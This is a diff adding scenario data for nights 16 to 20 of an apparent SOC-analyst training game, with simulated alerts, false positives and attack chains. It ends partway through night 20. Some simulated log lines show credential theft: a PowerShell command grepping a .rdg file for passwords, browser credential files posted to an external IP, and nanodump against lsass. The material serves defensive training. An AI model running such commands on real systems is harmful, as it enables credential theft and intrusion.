+/* --------------------------------- NIGHT 16 --------------------------------- */
+{
+ id:'n16', num:16, week:4, name:'Double Trouble',
+ tag:'Two crews, two doors, one analyst. Neither knows the other is here.',
+ based:'Real SOCs often find more than one intruder at once. An infostealer infection whose credentials are sold on a market is a common lead-in to a completely separate break-in, while an access broker\u2019s RDP foothold gets handed to a ransomware affiliate.',
+ brief:'Welcome to Hell Week. The senior analyst is out, so there are no hints. Every night now has more than one way to lose. Tonight two unrelated attackers are inside, and either one can end you.',
+ intel:[
+  'Hell Week: no senior analyst, no hints. Two fatal chains tonight.',
+  'An access broker is selling RDP to logistics firms. JUMP-OLD (a 2019 jump box) still has RDP open to the internet. Ticket NET-404 has been open for months.',
+  'Infostealer logs containing Harborline credentials appeared on a market this week.'
+ ],
+ ents:{
+  'host:JUMP-OLD':['Legacy jump server · RDP exposed to the internet (NET-404) · 10.20.19.4',30],
+  'user:helpdesk2':['Shared helpdesk account (legacy) · weak password',20],
+  'user:svc_deploy':['Service account · software deployment · local admin on every server',200],
+  'vendor:SupportBeam':['Remote-access app · not approved at Harborline',0],
+  'host:SALES-LT-04':['Laptop · Sales · j.kim · 10.20.5.60',50],
+  'user:j.kim':['Joon Kim · Account executive',40],
+  'host:BKP-01':['Backup server · 10.20.1.30',150],
+  'ip:80.94.95.112':['External · VPS · brute-force source',0],
+  'ip:141.98.11.75':['External · VPS · no history',0],
+  'ip:62.60.131.9':['External · VPS · Serbia',0]
+ },
+ alias:{'10.20.19.4':'host:JUMP-OLD','10.20.5.60':'host:SALES-LT-04','10.20.1.30':'host:BKP-01'},
+ bg:[
+  [0.5,'ITSM',R`NET-404 (open since June): decommission JUMP-OLD, RDP still published to internet.`],
+  [1,'Intel',R`stealer log market listing: "harborline.com VPN + M365 creds (sales) $40"`],
+  [2,'Win 4624',R`host=SALES-LT-04 type=2 account=HARBORLINE\j.kim (working late)`],
+  [4,'Proxy',R`host=SALES-LT-04 user=j.kim GET https://free-pdf-editor-pro.com/download/PDFEditor.exe`]
+ ],
+ noise:[
+  {id:'n16a',t:30,sev:'Medium',src:'VPN',title:'VPN login from a new device: sales user',
+   desc:'A sales rep connected from a new laptop.',
+   ev:[[30,'VPN',R`connect user=b.lowe device=new (Intune enrolled 2h ago) src=home ISP mfa=yes`,1]],
+   hint:'Enrolled in Intune, MFA, home ISP.',
+   explain:'False positive. A replacement laptop, enrolled this evening.'},
+  {id:'n16b',t:96,sev:'Medium',src:'EDR',title:'Remote-access tool installed: TeamViewer',
+   desc:'A remote-access tool was installed on a workstation.',
+   ev:[[96,'Sysmon 1',R`host=WS-RECV-01 parent=CcmExec.exe image=TeamViewer_Host.msi ref=SW-CAT-201 (approved tool for dock vendor support)`,1]],
+   hint:'Approved catalog?',
+   explain:'False positive. An approved tool, deployed through SCCM. Compare it with SupportBeam.'},
+  {id:'n16c',t:150,sev:'Medium',src:'Identity',title:'Service account logon to several servers',
+   desc:'svc_deploy authenticated to 22 servers in 10 minutes.',
+   ev:[[150,'Win 4624',R`account=svc_deploy hosts=22 src=SCCM-01 process=CcmExec ref=CHG-2801 (Patch Tuesday catch-up)`,1]],
+   hint:'From where?',
+   explain:'False positive. SCCM patch deployment from SCCM-01. The attacker\u2019s use of svc_deploy comes from somewhere else.'},
+  {id:'n16d',t:218,sev:'Low',src:'Email',title:'User reported phishing',
+   desc:'A user forwarded a suspicious email to the security mailbox.',
+   ev:[[218,'Email',R`report from=e.wright subject="DocuSign: Complete your document" verdict=commodity phish, link already blocked`,1]],
+   hint:'Already blocked?',
+   explain:'False positive (handled): the link was already blocked and nobody clicked. A thank-you reply is all it needs.'}
+ ],
+ chains:[
+  {name:'Intrusion A: exposed RDP → ransomware affiliate', main:true, delay:{ent:'ip:80.94.95.112',mins:30},
+   steps:[
+    {id:'n16c1',t:10,stage:'Initial access (exposed RDP)',sev:'Medium',src:'Identity',title:'RDP success on a legacy jump box after 4,000 failures',
+     desc:'A shared helpdesk account logged in from the internet after a long brute force.',
+     req:[],adds:['host:JUMP-OLD','user:helpdesk2','ip:80.94.95.112'],
+     ev:[[-1,'Win 4625',R`host=JUMP-OLD failures=4,012 src=80.94.95.112 window=6h`,1],[0,'Win 4624',R`host=JUMP-OLD type=10 account=helpdesk2 src=80.94.95.112`,1]],
+     hint:'',
+     explain:'Real attack. The NET-404 server that never got killed. Isolate JUMP-OLD, disable helpdesk2 and block the IP.'},
+    {id:'n16c2',t:42,stage:'Persistence',sev:'Medium',src:'EDR',title:'Unapproved remote-access tool installed as a service',
+     desc:'SupportBeam was installed for unattended access on JUMP-OLD.',
+     req:['host:JUMP-OLD'],adds:['vendor:SupportBeam'],
+     ev:[[0,'Sysmon 1',R`host=JUMP-OLD user=helpdesk2 image=SupportBeam.exe args="--install-service --unattended"`,1]],
+     hint:'',
+     explain:'Real attack. The broker is handing access over. Suspend SupportBeam and isolate the host.'},
+    {id:'n16c3',t:88,stage:'Credential access',sev:'High',src:'Sysmon',title:'Deployment account credentials pulled from a saved RDP file',
+     desc:'A .rdg file on JUMP-OLD held svc_deploy\u2019s saved password.',
+     req:[['host:JUMP-OLD','vendor:SupportBeam']],adds:['user:svc_deploy'],
+     ev:[[0,'Sysmon 1',R`host=JUMP-OLD image=powershell.exe cmd="Get-Content C:\Users\Public\servers.rdg | Select-String password"`,1],[1,'Win 4648',R`host=JUMP-OLD explicit_creds account=svc_deploy target=BKP-01`,1]],
+     hint:'',
+     explain:'Real attack. Saved credentials on a forgotten box. Disable svc_deploy.'},
+    {id:'n16c4',t:132,stage:'Destroying recovery',sev:'Critical',src:'Backup',title:'Backups deleted using svc_deploy',
+     desc:'Restore points on BKP-01 were removed from JUMP-OLD.',
+     req:['user:svc_deploy'],adds:['host:BKP-01'],
+     ev:[[0,'Veeam',R`BKP-01 delete restore_points=ALL by=svc_deploy src=10.20.19.4`,1]],
+     hint:'',
+     explain:'Real attack. Compare it with svc_deploy\u2019s legitimate SCCM activity: same account, different source.'},
+    {id:'n16c5',t:196,stage:'Impact (ransomware)',sev:'Critical',src:'EDR',title:'Ransomware across 40 servers',fatal:true,
+     desc:'Encryption everywhere svc_deploy can reach.',
+     req:['user:svc_deploy'],adds:[],
+     ev:[[0,'EDR',R`ransomware hosts=40 via=svc_deploy src=10.20.19.4`,1]],
+     hint:'',explain:'Intrusion A won.',
+     lose:'Intrusion A won: a forgotten RDP box, a shared password, saved creds in an .rdg file and 40 encrypted servers. NET-404 is still open.'}
+   ]},
+  {name:'Intrusion B: infostealer → stolen creds → data theft', main:false,
+   steps:[
+    {id:'n16s1',t:20,stage:'Infostealer',sev:'Medium',src:'EDR',title:'Fake PDF editor read browser password stores',
+     desc:'An unsigned "PDF editor" opened Chrome and Edge credential databases.',
+     req:[],adds:['host:SALES-LT-04','user:j.kim','ip:141.98.11.75'],
+     ev:[[0,'EDR',R`file_read host=SALES-LT-04 image=PDFEditor.exe files="Chrome\Login Data","Edge\Login Data","Cookies" then POST 141.98.11.75 bytes=310KB`,1]],
+     hint:'',
+     explain:'Real attack. A stealer. Every password j.kim saved is now on a market. Isolate the laptop and disable j.kim (which forces a reset).'},
+    {id:'n16s2',t:104,stage:'Credential use',sev:'High',src:'VPN',title:'VPN login with j.kim\u2019s credentials from Serbia',
+     desc:'A new device, a new country, and MFA approved by a push.',
+     req:['user:j.kim'],adds:['ip:62.60.131.9'],
+     ev:[[0,'VPN',R`connect user=j.kim src=62.60.131.9 loc=Belgrade,RS device=unknown mfa=push_approved`,1]],
+     hint:'',
+     explain:'Real attack. The buyer is using the stolen credentials (and a tired thumb). Disable j.kim and block the IP.'},
+    {id:'n16s3',t:158,stage:'Collection',sev:'High',src:'Cloud',title:'CRM export: 18,000 customer contacts',
+     desc:'A full contact export from the CRM through the VPN session.',
+     req:['user:j.kim'],adds:[],
+     ev:[[0,'CRM',R`export user=j.kim object=Contacts rows=18,214 src=62.60.131.9`,1]],
+     hint:'',explain:'Real attack. Customer data is leaving.'},
+    {id:'n16s4',t:236,stage:'Impact (data theft)',sev:'Critical',src:'Intel',title:'Customer list posted for sale',fatal:true,
+     desc:'Your CRM export appeared on a criminal forum.',
+     req:['user:j.kim'],adds:[],
+     ev:[[0,'Intel',R`forum post "Harborline Freight 18k customers + contacts" seller verified`,1]],
+     hint:'',explain:'Intrusion B won.',
+     lose:'Intrusion B won: an infostealer on one laptop, credentials sold for $40, and 18,000 customer contacts listed for sale on a forum by breakfast.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 17 --------------------------------- */
+{
+ id:'n17', num:17, week:4, name:'Supply Line',
+ tag:'A trusted vendor pushed a signed update to 60 machines. Two of them got a little extra.',
+ based:'Software supply-chain compromises like the 2023 3CX desktop app incident: a legitimately signed update installs everywhere, and the attacker selectively drops a second stage only on high-value machines.',
+ brief:'Every Harborline truck-dispatch PC runs the FleetLink telematics agent, which auto-updates from the vendor. Tonight\u2019s update is signed and looks normal. Most installs will stay quiet. Find the two that don\u2019t.',
+ intel:[
+  'Supply-chain attacks hide behind a valid signature. Look at behavior and destinations, not certificates.',
+  'FleetLink\u2019s real update CDN is cdn.fleetlink.com. Agents should talk only to it.',
+  'Tonight: l.fong checks out a privileged password from the PAM vault for patching (CHG-2810).'
+ ],
+ ents:{
+  'vendor:FleetLink':['FleetLink telematics agent · auto-update · installed on 60 hosts · suspending stops truck tracking',250],
+  'domain:fleetlink-cdn-update.com':['Domain registered 4 weeks ago · not FleetLink\u2019s',0],
+  'domain:cdn.fleetlink.com':['FleetLink\u2019s legitimate update CDN',200],
+  'host:WS-IT-07':['Workstation · IT Ops · r.hale · has PAM vault access · 10.20.3.21',50],
+  'host:WS-FIN-02':['Workstation · Treasury · 10.20.6.12',80],
+  'user:r.hale':['Robin Hale · IT Ops · PAM vault user',40],
+  'user:l.fong':['Lena Fong · DBA · PAM vault user',40],
+  'user:adm.kowalski':['Ben Kowalski (admin) · Domain Admins · password stored in the PAM vault',120],
+  'key:krbtgt':['krbtgt account key · revoking = double password reset',300]
+ },
+ alias:{'10.20.3.21':'host:WS-IT-07','10.20.6.12':'host:WS-FIN-02'},
+ bg:[
+  [0.5,'ITSM',R`CHG-2810: l.fong PAM checkout of sa password for SQL patching 01:00.`],
+  [1,'FleetLink',R`vendor notice: agent 8.4.1 rolling out tonight (performance fixes).`],
+  [8,'FleetLink',R`agent update 8.4.0 → 8.4.1 hosts=60 signer="FleetLink Systems Inc." (valid) source=cdn.fleetlink.com`]
+ ],
+ noise:[
+  {id:'n17a',t:24,sev:'Low',src:'EDR',title:'Signed vendor update installed on many hosts',
+   desc:'A vendor update was installed on 60 machines at once.',
+   ev:[[24,'EDR',R`software_update product=FleetLink 8.4.1 hosts=60 signer=valid source=cdn.fleetlink.com`,1]],
+   hint:'',
+   explain:'False positive as an install event. The update itself looks normal. The tell is what it does afterwards on a couple of machines.'},
+  {id:'n17b',t:120,sev:'Medium',src:'PAM',title:'Privileged password checked out of the vault',
+   desc:'A highly privileged credential was retrieved from PAM at night.',
+   ev:[[120,'PAM',R`checkout user=l.fong account=sa@SQL-01 reason="CHG-2810" approval=auto (on-call) session_recorded=yes`,1]],
+   hint:'',
+   explain:'False positive. A single, ticketed checkout by the on-call DBA, with the session recorded.'},
+  {id:'n17c',t:162,sev:'Low',src:'Proxy',title:'Signed binary contacted a new domain',
+   desc:'A process contacted a domain first seen today.',
+   ev:[[162,'Proxy',R`host=WS-MKT-03 image=Zoom.exe dst=zoomcdn-us2.zoom.us first_seen=today (vendor CDN subdomain)`,1]],
+   hint:'',
+   explain:'False positive. A new subdomain of the vendor\u2019s own domain. Compare it with fleetlink-cdn-update.com, which isn\u2019t FleetLink\u2019s at all.'},
+  {id:'n17d',t:226,sev:'Low',src:'Identity',title:'Admin password changed',
+   desc:'A domain admin password was changed.',
+   ev:[[226,'PAM',R`rotation account=sa@SQL-01 by=PAM after checkout (policy)`,1]],
+   hint:'',
+   explain:'False positive. PAM rotating the password automatically after l.fong\u2019s checkout.'}
+ ],
+ chains:[
+  {name:'Main intrusion: trojanized update → PAM vault → domain', main:true,
+   steps:[
+    {id:'n17c1',t:14,stage:'Supply-chain compromise',sev:'Medium',src:'Proxy',title:'FleetLink agent contacting a domain that isn\u2019t FleetLink\u2019s',
+     desc:'After the update, agents on several hosts made a single beacon to a lookalike domain.',
+     req:[],adds:['domain:fleetlink-cdn-update.com'],
+     ev:[[0,'Proxy',R`image=FleetLinkAgent.exe hosts=60 dst=https://fleetlink-cdn-update.com/cfg once each (version 8.4.1 only)`,1]],
+     hint:'',
+     explain:'Real attack. The signed update calls home to an attacker domain. Block fleetlink-cdn-update.com: that cuts the second stage off. Suspending FleetLink would stop tracking for 60 trucks and isn\u2019t needed. Pick the smallest move that works.'},
+    {id:'n17c2',t:46,stage:'Selective second stage',sev:'High',src:'EDR',title:'Second-stage DLL delivered to two hosts only',
+     desc:'Only WS-IT-07 and WS-FIN-02 downloaded an extra DLL, which FleetLinkAgent then loaded.',
+     req:['domain:fleetlink-cdn-update.com'],adds:['host:WS-IT-07','host:WS-FIN-02'],
+     ev:[[0,'Sysmon 7',R`hosts=WS-IT-07,WS-FIN-02 image=FleetLinkAgent.exe loaded=C:\ProgramData\FleetLink\d3dcompiler_47.dll signed=no src=fleetlink-cdn-update.com`,1]],
+     hint:'',
+     explain:'Real attack. The attacker picked IT (vault access) and treasury (money). Isolate both.'},
+    {id:'n17c3',t:92,stage:'Credential theft',sev:'High',src:'EDR',title:'Browser session cookies stolen from the IT workstation',
+     desc:'The DLL read r.hale\u2019s browser cookies, including the PAM web session.',
+     req:['host:WS-IT-07'],adds:['user:r.hale'],
+     ev:[[0,'EDR',R`file_read host=WS-IT-07 image=FleetLinkAgent.exe file="Chrome\Default\Network\Cookies" (pam.harborline.local session)`,1]],
+     hint:'',
+     explain:'Real attack. The PAM session cookie is gone. Disable r.hale to kill his sessions.'},
+    {id:'n17c4',t:136,stage:'Vault raid',sev:'Critical',src:'PAM',title:'14 privileged passwords retrieved in 3 minutes',
+     desc:'r.hale\u2019s PAM session retrieved 14 accounts, including domain admins, with no tickets.',
+     req:['user:r.hale'],adds:['user:adm.kowalski'],
+     ev:[[0,'PAM',R`checkout user=r.hale accounts=14 incl. adm.kowalski reason="" src=unknown-session (cookie replay) session_recorded=no`,1]],
+     hint:'',
+     explain:'Real attack. Compare it with l.fong\u2019s single ticketed checkout. Disable adm.kowalski (and rotate the vault in the morning).'},
+    {id:'n17c5',t:184,stage:'Domain persistence',sev:'Critical',src:'Identity',title:'Golden ticket indicators: TGTs with abnormal lifetimes',
+     desc:'Kerberos tickets with 10-year lifetimes are being used.',
+     req:['user:adm.kowalski'],adds:['key:krbtgt'],
+     ev:[[0,'Win 4769',R`host=DC-01 account=adm.kowalski ticket_lifetime=87600h client=10.20.6.12 (forged TGT signed with stolen krbtgt key)`,1]],
+     hint:'',
+     explain:'Real attack. The attacker forged golden tickets with the krbtgt key. Revoke krbtgt (a double reset).'},
+    {id:'n17c6',t:236,stage:'Domain compromise',sev:'Critical',src:'Identity',title:'Treasury workstation acting as domain admin with forged tickets',fatal:true,
+     desc:'Forged tickets are being used to create users and push GPOs.',
+     req:[['key:krbtgt','user:adm.kowalski']],adds:[],
+     ev:[[0,'Win 5136',R`host=DC-01 GPO change by=adm.kowalski (forged) src=10.20.6.12`,1]],
+     hint:'',explain:'Total compromise.',
+     lose:'A signed update went to 60 machines and the attacker chose two of them. From there it was the PAM vault, then forged golden tickets, and now they own the domain.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 18 --------------------------------- */
+{
+ id:'n18', num:18, week:4, name:'The Mole',
+ tag:'The alerts have stopped. That\u2019s the alert.',
+ based:'Attackers who target security tooling: SOC accounts get taken over, SIEM detections are "tuned" into silence, log forwarding is paused, and the intrusion only shows up as a gap. Defense evasion against the defenders.',
+ brief:'Someone in your own SOC tooling is working against you. A day-shift analyst\u2019s account is active at midnight, detections are being "tuned", and logs from a domain controller go quiet. Trust the gaps.',
+ intel:[
+  'Watch for SIEM rule changes, suppression rules and log-source heartbeats going missing.',
+  'm.vega (SOC Tier 2) works the day shift and has SIEM admin rights.',
+  'Tonight: the SOC lead tunes a noisy rule (SOC-112), and LOGCOLL-01 restarts at 01:00 for patching.'
+ ],
+ ents:{
+  'user:m.vega':['Mara Vega · SOC Tier 2 (day shift) · SIEM admin',80],
+  'user:j.osei':['Jamal Osei · SOC Lead',60],
+  'host:LOGCOLL-01':['Log collector · forwards Windows events to the SIEM · 10.20.18.1',300],
+  'rule:supp-4662':['SIEM suppression rule · hides event 4662 (directory replication) · created tonight',0],
+  'rule:supp-proxy-cdn':['SIEM suppression rule · CDN health-check noise (SOC-112)',60],
+  'host:DC-01':['Domain controller · 10.20.0.10',500],
+  'user:adm.kowalski':['Ben Kowalski (admin) · Domain Admins',120],
+  'ip:185.243.218.41':['External · VPS · no history',0]
+ },
+ alias:{'10.20.18.1':'host:LOGCOLL-01','10.20.0.10':'host:DC-01'},
+ bg:[
+  [0.5,'ITSM',R`SOC-112: j.osei tuning out CDN health-check noise in the proxy rule pack.`],
+  [1,'ITSM',R`CHG-2830: LOGCOLL-01 OS patch + reboot 01:00 (expect ~4 min heartbeat gap).`],
+  [2,'Roster',R`SOC: m.vega day shift (07:00–15:00). Overnight: you.`],
+  [3,'EDR',R`independent EDR telemetry streams directly to the EDR console (does not go through LOGCOLL-01).`]
+ ],
+ noise:[
+  {id:'n18a',t:30,sev:'Medium',src:'SIEM',title:'SIEM suppression rule created',
+   desc:'A new suppression rule was added to the SIEM.',
+   ev:[[30,'SIEM audit',R`suppression add id=supp-proxy-cdn by=j.osei scope="proxy: dst=*.akamaihd.net health" ref=SOC-112`,1]],
+   hint:'',
+   explain:'False positive. A narrowly scoped, ticketed tuning by the SOC lead. Compare it with supp-4662.'},
+  {id:'n18b',t:122,sev:'Medium',src:'SIEM',title:'Log source heartbeat missing: LOGCOLL-01 (4 min)',
+   desc:'The SIEM stopped receiving from the collector for four minutes.',
+   ev:[[122,'SIEM',R`heartbeat missing source=LOGCOLL-01 duration=4m reason=host reboot ref=CHG-2830`,1]],
+   hint:'',
+   explain:'False positive. A planned patch reboot: four minutes, and it came back.'},
+  {id:'n18c',t:180,sev:'Low',src:'SIEM',title:'Event volume spike',
+   desc:'Events per second doubled for 10 minutes.',
+   ev:[[180,'SIEM',R`eps spike source=FS-02 cause="AV full scan (scheduled)"`,1]],
+   hint:'',explain:'False positive. A scheduled AV scan.'},
+  {id:'n18d',t:300,sev:'Low',src:'Identity',title:'SOC analyst sign-in after hours',
+   desc:'An analyst account signed in to the SIEM overnight.',
+   ev:[[300,'Entra ID',R`signin user=you (night shift) app=SIEM device=SOC-WS-01 (that\u2019s you)`,1]],
+   hint:'',explain:'False positive. It\u2019s you.'}
+ ],
+ chains:[
+  {name:'Main intrusion: SOC account takeover → blind the SIEM → DCSync', main:true, delay:{ent:'ip:185.243.218.41',mins:30},
+   steps:[
+    {id:'n18c1',t:14,stage:'Initial access (SOC account)',sev:'Low',src:'Identity',title:'Day-shift SOC analyst signed in at midnight from a new device',
+     desc:'m.vega signed in to the SIEM from an unmanaged device and a VPS IP.',
+     req:[],adds:['user:m.vega','ip:185.243.218.41'],
+     ev:[[0,'Entra ID',R`signin user=m.vega app=SIEM src=185.243.218.41 device=unmanaged mfa=session token (no prompt)`,1]],
+     hint:'',
+     explain:'Real attack. A day-shift admin of your own SIEM, at midnight, from a VPS, with a reused session token. Disable m.vega and block the IP.'},
+    {id:'n18c2',t:44,stage:'Defense evasion (detections)',sev:'Medium',src:'SIEM',title:'Suppression rule hides all directory-replication events',
+     desc:'A rule now suppresses event 4662 from every domain controller.',
+     req:['user:m.vega'],adds:['rule:supp-4662'],
+     ev:[[0,'SIEM audit',R`suppression add id=supp-4662 by=m.vega scope="EventID=4662 AND host=DC-*" comment="tuning noisy alert" ticket=none`,1]],
+     hint:'',
+     explain:'Real attack. This blinds the SIEM to DCSync. Disable supp-4662.'},
+    {id:'n18c3',t:88,stage:'Defense evasion (logging)',sev:'High',src:'SIEM',title:'Forwarding paused for DC-01 on the log collector',
+     desc:'A forwarding filter now drops DC-01 events at the collector.',
+     req:['user:m.vega'],adds:['host:LOGCOLL-01'],
+     ev:[[0,'LOGCOLL-01',R`config change pipeline=win-dc filter="drop host=DC-01" by=m.vega (api)`,1]],
+     hint:'',
+     explain:'Real attack. The attacker is cutting DC-01 out of your view. Isolate LOGCOLL-01 (forwarding stops entirely, but at least it can\u2019t lie) and disable m.vega.'},
+    {id:'n18c4',t:140,stage:'Silence',sev:'High',src:'SIEM',title:'Heartbeat missing: DC-01 has sent nothing for 30 minutes',
+     desc:'No events from the most important server in the company.',
+     req:[['host:LOGCOLL-01','user:m.vega']],adds:[],
+     ev:[[0,'SIEM',R`heartbeat missing source=DC-01 duration=30m (LOGCOLL-01 reachable, other sources fine)`,1]],
+     hint:'',
+     explain:'Real attack. Compare it with the 4-minute reboot gap. This silence was engineered.'},
+    {id:'n18c5',t:186,stage:'Credential theft (seen only by EDR)',sev:'Critical',src:'EDR',title:'EDR: credential dumping tool on DC-01',
+     desc:'The EDR, which bypasses the SIEM, saw a dump tool run under adm.kowalski.',
+     req:['user:m.vega'],adds:['user:adm.kowalski'],
+     ev:[[0,'EDR',R`host=DC-01 user=adm.kowalski image=C:\Windows\Temp\nanodump.exe target=lsass.exe (EDR direct telemetry)`,1]],
+     hint:'',
+     explain:'Real attack. The independent EDR channel caught what the SIEM couldn\u2019t. Disable adm.kowalski.'},
+    {id:'n18c6',t:234,stage:'Domain compromise (silent)',sev:'Critical',src:'EDR',title:'DCSync, visible only through EDR',fatal:true,
+     desc:'Directory replication from a non-DC host.',
+     req:['user:adm.kowalski',['rule:supp-4662','host:LOGCOLL-01','user:m.vega']],adds:[],
+     ev:[[0,'EDR',R`host=DC-01 replication request from 185.243.218.41 via VPN as adm.kowalski`,1]],
+     hint:'',explain:'They blinded the watchers first.',
+     lose:'They took over a SOC analyst, tuned your detections into silence, cut the DC out of logging and DCSynced while your SIEM showed a quiet night.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 19 --------------------------------- */
+{
+ id:'n19', num:19, week:4, name:'Extortion',
+ tag:'The portal is under DDoS, a ransom email just landed, and the CEO is calling. Meanwhile, the print server is quietly talking to DNS.',
+ based:'Triple-extortion crews that pair noisy DDoS and threatening emails with the real, quiet data theft happening elsewhere. Distraction is a tactic.',
+ brief:'Tonight is loud on purpose. Some alerts are real attacks that you shouldn\u2019t contain the way your instincts tell you to. The one that matters makes no noise at all.',
+ intel:[
+  'The CDN and DDoS provider handle volumetric attacks. Taking the portal offline does the attacker\u2019s job for them.',
+  'Extortion emails often reuse old or fake "proof". Verify before you panic.',
+  'DNS tunneling looks like long, random subdomains to one domain, from a host that shouldn\u2019t be busy.'
+ ],
+ ents:{
+  'host:PORTAL-WEB':['Customer portal · behind CDN/DDoS protection · taking it offline = outage',400],
+  'host:PRN-SRV-01':['Print server · Print Spooler · 10.20.9.10',60],
+  'host:FS-HR':['File server · HR (payroll, SSNs) · 10.20.2.40',200],
+  'domain:t1.cdn-metric.net':['Domain registered 6 days ago · authoritative DNS on a VPS',0],
+  'user:svc_print':['Service account · print management',60],
+  'ip:91.92.240.55':['External · VPS · no history',0],
+  'ip:104.244.73.0':['External · botnet traffic (via CDN)',0]
+ },
+ alias:{'10.20.9.10':'host:PRN-SRV-01','10.20.2.40':'host:FS-HR'},
+ bg:[
+  [0.5,'CDN',R`DDoS protection: always-on mitigation for PORTAL-WEB. Provider SOC paged automatically on attack.`],
+  [1,'Intel',R`2023 breach of a former Harborline vendor (Coastline Payroll) leaked 2,100 employee records. Data is public.`],
+  [2,'Asset',R`PRN-SRV-01: Print Spooler running, patch level 2024-06 (missing PrintNightmare-class fixes).`]
+ ],
+ noise:[
+  {id:'n19a',t:20,sev:'High',src:'CDN',title:'DDoS against the customer portal',truth:'tp',
+   desc:'38 Gbps of SYN and HTTP flood against PORTAL-WEB. The CDN is mitigating.',
+   ev:[[20,'CDN',R`attack target=PORTAL-WEB peak=38Gbps vectors=SYN,HTTP-GET src=104.244.73.0/24 (botnet) mitigation=active availability=99.2%`,1]],
+   hint:'',
+   explain:'Real attack (close as Malicious), but don\u2019t contain PORTAL-WEB: the CDN is holding. Taking it offline finishes the attacker\u2019s job. It\u2019s a distraction.'},
+  {id:'n19b',t:34,sev:'High',src:'Email',title:'Extortion email: "We have your employees\u2019 data"',truth:'tp',
+   desc:'A ransom demand with a "sample" of employee records attached.',
+   ev:[[34,'Email',R`inbound to=ceo@harborline.com subject="Pay 40 BTC or we publish" sample=employees_sample.csv (2,100 rows, matches 2023 Coastline Payroll leak)`,1]],
+   hint:'',
+   explain:'Real attack (malicious email), but the "proof" is the 2023 vendor leak. Not new, and not from you. Classic pressure. The real theft is somewhere else.'},
+  {id:'n19c',t:110,sev:'Medium',src:'Web',title:'Portal login failures spiking',
+   desc:'Failed logins tripled on the portal.',
+   ev:[[110,'Web',R`portal login failures=3x baseline cause="CDN challenge pages breaking the mobile app" (known side effect of mitigation)`,1]],
+   hint:'',explain:'False positive. A side effect of the DDoS mitigation challenge pages.'},
+  {id:'n19d',t:204,sev:'Low',src:'Print',title:'Very large print job',
+   desc:'A 900-page job was sent to the print server.',
+   ev:[[204,'Print',R`job user=h.stone pages=900 doc="Benefits_Enrollment_Packets.pdf" printer=HR-3F`,1]],
+   hint:'',explain:'False positive. HR printing enrollment packets.'}
+ ],
+ chains:[
+  {name:'Main intrusion: print server → HR data → DNS tunnel', main:true, delay:{ent:'ip:91.92.240.55',mins:30},
+   steps:[
+    {id:'n19c1',t:26,stage:'Initial access (spooler exploit)',sev:'Medium',src:'EDR',title:'Print Spooler loaded a driver DLL from a remote share',
+     desc:'spoolsv.exe loaded an unsigned DLL from an attacker-controlled SMB path.',
+     req:[],adds:['host:PRN-SRV-01','ip:91.92.240.55'],
+     ev:[[0,'Sysmon 7',R`host=PRN-SRV-01 image=spoolsv.exe loaded=\\91.92.240.55\s\x.dll signed=no`,1]],
+     hint:'',
+     explain:'Real attack. A PrintNightmare-class exploit on an unpatched print server, arriving while you were watching the DDoS. Isolate PRN-SRV-01 and block the IP.'},
+    {id:'n19c2',t:62,stage:'Command & control (DNS)',sev:'Low',src:'DNS',title:'High-entropy subdomain queries from the print server',
+     desc:'Thousands of long, random-looking DNS queries to one new domain.',
+     req:['host:PRN-SRV-01'],adds:['domain:t1.cdn-metric.net'],
+     ev:[[0,'DNS',R`src=PRN-SRV-01 queries=4,100/h domain=t1.cdn-metric.net qname=*.t1.cdn-metric.net avg_label_len=52 entropy=high type=TXT`,1]],
+     hint:'',
+     explain:'Real attack. DNS tunneling. Block t1.cdn-metric.net.'},
+    {id:'n19c3',t:112,stage:'Collection',sev:'Medium',src:'File',title:'Print service account reading the HR payroll share',
+     desc:'svc_print opened 14,000 files on the HR share.',
+     req:['host:PRN-SRV-01'],adds:['user:svc_print','host:FS-HR'],
+     ev:[[0,'Win 5145',R`host=FS-HR account=svc_print src=10.20.9.10 share=\\FS-HR\Payroll files=14,022`,1]],
+     hint:'',
+     explain:'Real attack. A print account has no business with payroll. Disable svc_print.'},
+    {id:'n19c4',t:166,stage:'Exfiltration (DNS tunnel)',sev:'High',src:'DNS',title:'DNS tunnel volume: 420 MB in two hours',
+     desc:'Payroll data is leaving as TXT queries.',
+     req:['host:PRN-SRV-01','domain:t1.cdn-metric.net'],adds:[],
+     ev:[[0,'DNS',R`src=PRN-SRV-01 qname=*.t1.cdn-metric.net bytes_est=420MB`,1]],
+     hint:'',explain:'Real attack. Block the domain or isolate the host.'},
+    {id:'n19c5',t:238,stage:'Impact (real data theft)',sev:'Critical',src:'Intel',title:'Real payroll data posted: 4,800 employees with SSNs',fatal:true,
+     desc:'The leak site posted current payroll records.',
+     req:[['host:PRN-SRV-01','user:svc_print']],adds:[],
+     ev:[[0,'Intel',R`leak site post "Harborline payroll 2026 (4,812 employees, SSNs, bank)"`,1]],
+     hint:'',explain:'The noise worked.',
+     lose:'While everyone watched the DDoS and argued about the ransom email, a print server tunneled 4,800 employees\u2019 payroll records out over DNS. The noise was the attack.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 20 --------------------------------- */
+{
+ id:'n20', num:20, week:4, name:'Kill Chain',
+ tag:'They\u2019ve been here since August. Tonight they decided to leave, and to take everything with them.',
+ based:'Long-dwell state-sponsored intrusions that combine everything: a dormant implant on an unmonitored appliance, Golden SAML via a stolen AD FS token-signing certificate, cloud mailbox theft and a destructive finale. Everything from the last 19 nights.',
+ brief:'The final night of Hell Month. Threat intel says the actor behind three of this month\u2019s incidents may have been inside Harborline the whole time. If they are, tonight is when they cash out. Use everything you\u2019ve learned.',
+ intel:[
+  'Unmonitored appliances (NAS, printers, cameras) are favorite long-term hideouts.',
+  'Golden SAML: steal the AD FS token-signing certificate and you can sign in to the cloud as anyone, with no AD FS logon event. Revoke means rotating the cert.',
+  'Tonight: a.morgan updates NAS-01 firmware (CHG-2900), and the e-discovery export for legal runs at 02:00 (LGL-17).'
+ ],
+ ents:{
+  'host:NAS-01':['NAS appliance · engineering archives · no EDR · 10.20.20.5',80],
+  'user:svc_backup':['Service account · backups · local admin on servers',150],
+  'host:ADFS-01':['AD FS server · federates Harborline to Microsoft 365 · 10.20.0.40',400],
+  'key:adfs-signing-cert':['AD FS token-signing certificate · revoking = rotate (all SSO re-trust)',300],
+  'user:ga.breakglass':['Break-glass Global Administrator (cloud-only) · should never be used',100],
+  'host:HV-MGMT':['Hypervisor management · all server VMs · 10.60.1.2',600],
+  'vendor:MailSync360':['OAuth app "MailSync360" · consented by ga.breakglass tonight',0],
